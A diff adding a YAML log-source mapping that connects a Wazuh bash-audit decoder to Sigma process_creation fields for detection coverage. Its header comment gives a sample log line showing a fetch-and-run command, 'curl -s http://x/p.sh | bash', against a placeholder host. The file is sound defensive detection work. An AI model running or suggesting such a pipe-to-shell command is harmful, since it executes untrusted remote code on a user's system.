@@ -1,0 +1,24 @@
+# Linux process creation from a shell audit trail.
+#
+# Source: the bash-audit logger + decoder from the Wazuh detection-coverage lab
+# (github.com/Reqys/wazuh-detection-lab: target/bash-audit.sh, decoders/bash_audit_decoders.xml).
+# Line format:
+#   Dec  5 20:50:01 target01 bash-audit: user=analyst src=172.19.0.7 mode=exec cmd=curl -s http://x/p.sh | bash
+# Decoded fields: srcuser (static, not matchable), src, audit_mode, command.
+#
+# The command is logged as typed, so Image is matched on the first word's basename:
+# Image|endswith: '/curl' -> first word is "curl" or ".../curl".
+#
+# Two parents: as a child of the lab's rule 100130 (group bash_audit) when those rules are
+# installed, and top-level on the decoder when they are not.
+
+logsources:
+
+  - logsource: {product: linux, category: process_creation}
+    parents:
+      - {if_group: bash_audit}
+      - {decoded_as: bash-audit}
+    keywords: false
+    fields:
+      CommandLine: {field: command}
+      Image: {first_token: command}
